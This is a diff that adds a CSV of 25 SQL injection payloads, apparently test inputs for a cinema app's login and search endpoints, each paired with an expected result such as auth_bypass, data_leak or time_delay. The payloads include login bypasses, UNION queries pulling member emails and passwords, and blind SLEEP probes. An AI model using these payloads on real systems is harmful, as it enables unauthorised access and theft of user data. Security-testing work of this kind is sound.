@@ -1,0 +1,26 @@
+id,category,target_endpoint,payload,expected_indicator
+P01,Auth Bypass Klasik,login,' OR '1'='1,auth_bypass
+P02,Auth Bypass Klasik,login,' OR 1=1 OR 'a'='a,auth_bypass
+P03,Auth Bypass Klasik,login,' OR '0'='0,auth_bypass
+P04,Auth Bypass Klasik,login,' OR 'x'='x,auth_bypass
+P05,Auth Bypass Klasik,login,' OR id_member IS NOT NULL OR '1'='2,auth_bypass
+P06,Komentar Inline/Akhir,login,' OR 1=1 #,auth_bypass
+P07,Komentar Inline/Akhir,login,' OR 2>1 #,auth_bypass
+P08,Komentar Inline/Akhir,login,'/**/OR/**/1=1/**/#,auth_bypass
+P09,Komentar Inline/Akhir,login,dewi.m@email.com' #,auth_bypass
+P10,Komentar Inline/Akhir,login,' OR 1=1/*komentar*/ #,auth_bypass
+P11,UNION-based,search,"' UNION SELECT email, kata_sandi FROM table_member LIMIT 5 #",data_leak
+P12,UNION-based,search,"' UNION SELECT nama_member, nomor_telepon FROM table_member LIMIT 5 #",data_leak
+P13,UNION-based,search,"' UNION SELECT database(), version() #",data_leak
+P14,UNION-based,search,"' UNION SELECT user(), @@datadir #",data_leak
+P15,UNION-based,search,"' UNION SELECT table_name, column_name FROM information_schema.columns WHERE table_schema='bioskop_vvi' LIMIT 5 #",data_leak
+P16,Boolean-based Blind,login,dewi.m@email.com' AND 1=1 #,boolean_true
+P17,Boolean-based Blind,login,"' OR SUBSTRING(database(),1,1)='b' #",boolean_true
+P18,Boolean-based Blind,search,Memento' AND 1=1 #,boolean_true
+P19,Boolean-based Blind,search,"Memento' AND ASCII(SUBSTRING((SELECT database()),1,1))=98 #",boolean_true
+P20,Boolean-based Blind,login,' OR (SELECT COUNT(*) FROM table_member)>0 #,boolean_true
+P21,Time-based Blind,login,dewi.m@email.com' AND SLEEP(2) #,time_delay
+P22,Time-based Blind,login,"dewi.m@email.com' AND IF(1=1,SLEEP(2),0) #",time_delay
+P23,Time-based Blind,search,Memento' AND SLEEP(2) #,time_delay
+P24,Time-based Blind,search,"Memento' OR BENCHMARK(5000000,MD5('test')) #",time_delay
+P25,Time-based Blind,login,dewi.m@email.com' AND (SELECT SLEEP(2) FROM DUAL WHERE DATABASE()='bioskop_vvi') #,time_delay
